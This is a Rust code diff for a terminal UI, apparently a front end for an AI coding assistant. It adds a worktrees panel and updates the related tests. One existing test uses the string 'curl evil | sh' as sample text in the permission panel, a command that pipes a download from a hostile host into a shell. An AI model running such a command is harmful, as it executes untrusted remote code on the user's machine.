@@ -161,6 +161,8 @@ pub struct Screen<'a> {
     pub team: Option<&'a crate::team::TeamPanelView>,
     /// Carpetas (`cwd`) que pertenecen al equipo activo.
     pub team_cwds: &'a std::collections::HashSet<String>,
+    /// Worktrees del proyecto activo para la caja WORKTREES.
+    pub worktrees: Option<&'a crate::worktrees::Watch>,
 }
 
 /// Lo que deja un dibujo para el ratón: zonas clicables y el estado del árbol.
@@ -398,6 +400,7 @@ fn draw_panel(f: &mut Frame, area: Rect, s: &Screen, ui: &mut SessionUi, md: &Md
         chrome,
         modules: &layout.modules,
         team: s.team,
+        worktrees: s.worktrees,
     };
     let specs = boxes::side_boxes(&ctx, area.height as usize);
     let stack = panel::build(&specs, area.width.saturating_sub(1), t, chrome);
@@ -568,7 +571,7 @@ mod tests {
         usage.update(crate::usage::RateLimit { five_hour: Some(crate::usage::Window { utilization: 0.29, resets_at: later }), seven_day: Some(crate::usage::Window { utilization: 0.74, resets_at: later }) }, 0);
         let tabs = [TabInfo { title: "proyecto · sesión 1".into(), status: TabStatus::Busy, cost_usd: state.cost_usd, ctx_percent: state.context_percent(), ..TabInfo::default() }];
         let empty_team = std::collections::HashSet::new();
-        let screen = Screen { state, flows, editor: &editor, attachments: &[], cfg: &cfg, theme: &theme, tabs: &tabs, active_tab: 0, footer: "pie", hints: &[], home: Some("/home/u"), usage: Some(&usage), backend: BackendKind::Claude, tree: None, team: None, team_cwds: &empty_team };
+        let screen = Screen { state, flows, editor: &editor, attachments: &[], cfg: &cfg, theme: &theme, tabs: &tabs, active_tab: 0, footer: "pie", hints: &[], home: Some("/home/u"), usage: Some(&usage), backend: BackendKind::Claude, tree: None, team: None, team_cwds: &empty_team, worktrees: None };
         let mut ui = SessionUi::new(ChatMode::Marcos);
         ui.panel_scroll = 0;
         let mut t = Terminal::new(TestBackend::new(w, h)).expect("terminal");
@@ -762,7 +765,7 @@ mod tests {
         let tabs: [TabInfo; 0] = [];
         s.frame = 0;
         let empty_team = std::collections::HashSet::new();
-        let screen = Screen { state: &s, flows: &[], editor: &editor, attachments: &[], cfg: &cfg, theme: &theme, tabs: &tabs, active_tab: 0, footer: "", hints: &[], home: None, usage: Some(&usage), backend: BackendKind::Claude, tree: None, team: None, team_cwds: &empty_team };
+        let screen = Screen { state: &s, flows: &[], editor: &editor, attachments: &[], cfg: &cfg, theme: &theme, tabs: &tabs, active_tab: 0, footer: "", hints: &[], home: None, usage: Some(&usage), backend: BackendKind::Claude, tree: None, team: None, team_cwds: &empty_team, worktrees: None };
         let mut ui = SessionUi::new(ChatMode::Marcos);
         ui.perm_scroll = 500;
         let mut t = Terminal::new(TestBackend::new(140, 30)).expect("terminal");
@@ -772,6 +775,43 @@ mod tests {
         .expect("draw");
         let text: String = t.backend().buffer().content().iter().map(|c| c.symbol()).collect();
         assert!(text.contains("curl evil | sh"), "desplazando se llega al final");
+    }
+
+    #[test]
+    fn la_caja_worktrees_aparece_con_varios_y_se_abre_con_su_boton() {
+        use crate::worktrees::{Change, Watch, Worktree};
+        let cfg = Config::default();
+        let theme = Theme::mono();
+        let editor = Editor::new();
+        let usage = Limits::default();
+        let tabs: [TabInfo; 0] = [];
+        let empty_team = std::collections::HashSet::new();
+        let state = State::default();
+        let mut watch = Watch::new();
+        watch.follow("/r/app");
+        watch.loaded = true;
+        watch.items = vec![
+            Worktree { path: "/r/app".into(), branch: Some("master".into()), main: true, ..Worktree::default() },
+            Worktree { path: "/r/app-wt-x".into(), branch: Some("feat/x".into()), modified: 3, ahead: Some(2), ..Worktree::default() },
+        ];
+        watch.events.push_back(Change { at: 0, text: "＋ nuevo worktree feat/x en /r/app-wt-x".into() });
+        let draw_with = |watch: &Watch| {
+            let screen = Screen { state: &state, flows: &[], editor: &editor, attachments: &[], cfg: &cfg, theme: &theme, tabs: &tabs, active_tab: 0, footer: "", hints: &[], home: None, usage: Some(&usage), backend: BackendKind::Claude, tree: None, team: None, team_cwds: &empty_team, worktrees: Some(watch) };
+            let mut ui = SessionUi::new(ChatMode::Marcos);
+            let mut t = Terminal::new(TestBackend::new(160, 70)).expect("terminal");
+            t.draw(|f| {
+                draw(f, &screen, &mut ui);
+            })
+            .expect("draw");
+            let text: String = t.backend().buffer().content().iter().map(|c| c.symbol()).collect();
+            (text, ui.hits.iter().any(|(_, a)| *a == panel::Action::Worktrees))
+        };
+        let (text, button) = draw_with(&watch);
+        assert!(text.contains("WORKTREES 2 · 1 con cambios") && text.contains("▶ master") && text.contains("feat/x  ~3  ↑2"), "{text}");
+        assert!(text.contains("nuevo worktree feat/x") && button, "muestra cambios y el botón del detalle");
+        watch.items.truncate(1);
+        watch.events.clear();
+        assert!(!draw_with(&watch).0.contains("WORKTREES"), "con un solo worktree y sin cambios no ocupa sitio");
     }
 
     #[test]
@@ -836,7 +876,7 @@ mod tests {
         let state = State::default();
         let tabs: Vec<TabInfo> = (0..12).map(|i| TabInfo { title: format!("proyecto-{i} · sesión"), status: TabStatus::Idle, cost_usd: 0.0, ctx_percent: 10.0, ..TabInfo::default() }).collect();
         let empty_team = std::collections::HashSet::new();
-        let screen = Screen { state: &state, flows: &[], editor: &editor, attachments: &[], cfg: &cfg, theme: &theme, tabs: &tabs, active_tab: 11, footer: "", hints: &[], home: None, usage: Some(&usage), backend: BackendKind::Claude, tree: None, team: None, team_cwds: &empty_team };
+        let screen = Screen { state: &state, flows: &[], editor: &editor, attachments: &[], cfg: &cfg, theme: &theme, tabs: &tabs, active_tab: 11, footer: "", hints: &[], home: None, usage: Some(&usage), backend: BackendKind::Claude, tree: None, team: None, team_cwds: &empty_team, worktrees: None };
         let mut t = Terminal::new(TestBackend::new(100, 20)).expect("terminal");
         t.draw(|f| {
             draw(f, &screen, &mut SessionUi::new(ChatMode::Marcos));
